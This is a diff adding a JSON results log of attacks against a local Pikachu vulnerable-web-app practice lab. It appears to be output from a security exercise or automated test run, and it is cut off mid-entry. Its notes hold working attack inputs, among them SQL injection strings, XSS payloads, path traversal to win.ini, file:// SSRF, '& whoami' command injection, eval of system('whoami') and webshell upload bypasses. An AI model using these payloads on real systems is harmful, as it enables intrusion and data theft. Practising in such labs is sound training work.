@@ -1,0 +1,317 @@
+[
+  {
+    "name": "暴力破解-表单(无防护)",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/burteforce/bf_form.php",
+    "note": "字典尝试 4 次，admin/123456 登录成功",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "暴力破解-前端验证码",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/burteforce/bf_client.php",
+    "note": "直接 POST 绕过前端 JS 验证码校验",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "暴力破解-服务端验证码",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/burteforce/bf_server.php",
+    "note": "验证码以明文 cookie bf[vcode]=g78phz 下发，可复用重放",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "暴力破解-token",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/burteforce/bf_token.php",
+    "note": "每次 GET 取新 token 后提交，token 仅防重放不防暴力",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-数字型",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_id.php",
+    "note": "id=1 union select user(),version() #",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-字符型",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_str.php",
+    "note": "name=' union select user(),version() #",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-搜索型",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_search.php",
+    "note": "name=%' union select user(),version(),database() #",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-xx型",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_x.php",
+    "note": "name=') union select user(),version() #",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-宽字节",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_widebyte.php",
+    "note": "%df' union select user(),version() #（GBK 吃掉转义反斜杠）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-布尔盲注",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_blind_b.php",
+    "note": "1=1 为真/1=2 为假，逐字符猜出库名: pikachu",
+    "snippet": "db=pikachu"
+  },
+  {
+    "name": "SQL注入-时间盲注",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_blind_t.php",
+    "note": "database() 首字符为 p 时 sleep(2)，实测 2.04s",
+    "snippet": "elapsed=2.04s"
+  },
+  {
+    "name": "SQL注入-insert 报错",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_iu/sqli_reg.php",
+    "note": "注册 username 注入 updatexml，报错回显库名 pikachu",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-update 二次注入",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_iu/sqli_edit.php",
+    "note": "lili 登录后 sex 参数注入，把 email 改成 user()（会员页在 PHP 7.3 因 MYSQL_ASSOC 未定义不显示，用搜索页验证）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SQL注入-Header(User-Agent)",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_header/sqli_header.php",
+    "note": "登录后把 User-Agent 未转义写入 httpinfo，报错回显库名",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "XSS-反射型GET",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_reflected_get.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "<img src=x onerror=\"alert('xss');document.body.innerHTML='<h1 style=color:red>XS"
+  },
+  {
+    "name": "XSS-反射型POST",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xsspost/xss_reflected_post.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "<img src=x onerror=\"alert('xss');document.body.innerHTML='<h1 style=color:red>XS"
+  },
+  {
+    "name": "XSS-存储型",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_stored.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "<img src=x onerror=\"alert('xss');document.body.innerHTML='<h1 style=color:red>XS"
+  },
+  {
+    "name": "XSS-DOM",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_dom.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "'><img src=x onerror=alert('dom')>"
+  },
+  {
+    "name": "XSS-DOM-X",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_dom_x.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "'><img src=x onerror=alert('domx')>"
+  },
+  {
+    "name": "XSS-01过滤script",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_01.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "<img src=x onerror=alert('xss01')>"
+  },
+  {
+    "name": "XSS-02单引号",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_02.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "' onclick='alert('xss02')"
+  },
+  {
+    "name": "XSS-03 href",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_03.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "javascript:alert('xss03')"
+  },
+  {
+    "name": "XSS-04 JS变量",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xss_04.php",
+    "note": "payload 回显/入库/触发点存在，浏览器执行截图验证",
+    "snippet": "';alert('xss04');//"
+  },
+  {
+    "name": "XSS-盲打",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xss/xssblind/admin.php",
+    "note": "payload 入库，admin 登录后台触发（存储型盲打）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "CSRF-get",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/csrf/csrfget/csrf_get_edit.php",
+    "note": "已登录会话被跨站 GET 修改资料（地址变 HACKED-ADDR）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "CSRF-post",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/csrf/csrfpost/csrf_post_edit.php",
+    "note": "跨站 POST 修改资料（地址变 POST-HACKED）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "CSRF-token",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/csrf/csrftoken/token_get_edit.php",
+    "note": "无/错 token 被拒；重新取 token 后立即提交才修改成功",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "越权-水平",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/overpermission/op1/op1_mem.php",
+    "note": "lucy 登录后可查看 kobe 的资料",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "越权-垂直",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/overpermission/op2/op2_admin_edit.php",
+    "note": "pikachu(level2) 直接 POST admin_edit 建号 op2pwn，管理员后台可见",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "文件包含-本地",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/fileinclude/fi_local.php",
+    "note": "filename=../../../../Windows/win.ini 读出系统文件",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "文件包含-远程",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/fileinclude/fi_remote.php",
+    "note": "allow_url_include=On，包含远程 shell.txt 执行命令",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "文件上传-客户端校验",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/unsafeupload/clientcheck.php",
+    "note": "前端 JS 校验，直接 POST 上传 shell_client.php 并执行",
+    "snippet": "UPLOAD_RCE:laptop-30l7eth9\\xiedaxian"
+  },
+  {
+    "name": "文件上传-MIME校验",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/unsafeupload/servercheck.php",
+    "note": "Content-Type 伪装 image/png 绕过 MIME 检查并执行",
+    "snippet": "UPLOAD_RCE:laptop-30l7eth9\\xiedaxian"
+  },
+  {
+    "name": "文件上传-getimagesize 绕过",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/unsafeupload/getimagesize.php",
+    "note": "PNG 图片尾附 PHP 代码通过 getimagesize，再经 LFI 包含执行",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "目录遍历",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/dir/dir_list.php",
+    "note": "title=../../../../Windows/win.ini 越权读取任意文件",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "敏感信息泄露",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/infoleak/findabc.php",
+    "note": "源码注释泄露账号 lili/123456，登录后 cookie abc[pw]=md5(明文)=e10adc3949ba59abbe56e057f20f883e",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SSRF-curl",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/ssrf/ssrf_curl.php",
+    "note": "url=file:///C:/Windows/win.ini 读取本地文件",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "SSRF-file_get_contents",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/ssrf/ssrf_fgc.php",
+    "note": "file=file:///C:/Windows/win.ini 读取本地文件",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "RCE-ping 命令拼接",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/rce/rce_ping.php",
+    "note": "ipaddress=127.0.0.1 & whoami 执行额外命令",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "RCE-eval",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/rce/rce_eval.php",
+    "note": "txt=system('whoami'); 直接执行 PHP",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "反序列化",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/unserilization/unser.php",
+    "note": "o=O:1:\"S\"... 触发 S::__construct 回显 XSS",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "XXE",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/xxe/xxe_1.php",
+    "note": "外部实体读取 file:///C:/Windows/win.ini",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  },
+  {
+    "name": "URL跳转",
+    "ok": true,
